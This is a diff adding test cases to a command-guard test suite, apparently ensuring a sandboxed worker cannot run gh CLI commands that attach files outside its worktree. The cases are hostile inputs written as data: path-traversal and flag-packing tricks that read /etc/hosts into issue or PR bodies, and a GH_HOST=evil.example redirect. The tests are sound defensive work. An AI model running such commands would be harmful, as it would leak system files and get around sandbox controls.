@@ -915,6 +915,19 @@ describe("guardBash", () => {
     ["gh pr create --body-file=../other/notes.md", "worker"],
     ["gh pr comment 12 --body-file *.md", "worker"],
     ["gh issue create -F $HOME/notes", "worker"],
+    // gh issue create runs outside the sandbox, so its body file must be in the worktree
+    ["gh issue create --body-file /etc/hosts", "worker"],
+    ["gh issue create -F ../other/x.md", "worker"],
+    // An `=` in a whole-file path is part of the path, not a field name
+    ["gh issue create --body-file x=/../../../etc/hosts", "worker"],
+    ["gh pr create -F /etc/a=b", "worker"],
+    ["gh api repos/o/r/issues --input=x=/../../../etc/hosts", "worker"],
+    ["gh pr create --recover x=@y/../../../etc/hosts", "worker"],
+    // -F after short options that take no value, and its value in the same word
+    ["gh pr create -dF /etc/hosts", "worker"],
+    ["gh issue create -wF/etc/hosts", "worker"],
+    ["gh api repos/o/r/issues -iF body=@/etc/hosts", "worker"],
+    ["gh api repos/o/r/issues -Fbody=@/etc/hosts", "worker"],
     ["gh api graphql -F query=@/etc/hosts", "worker"],
     ["gh api repos/o/r/issues --input ~/notes.json", "worker"],
     ["GH_HOST=evil.example gh pr view 1", "worker"],
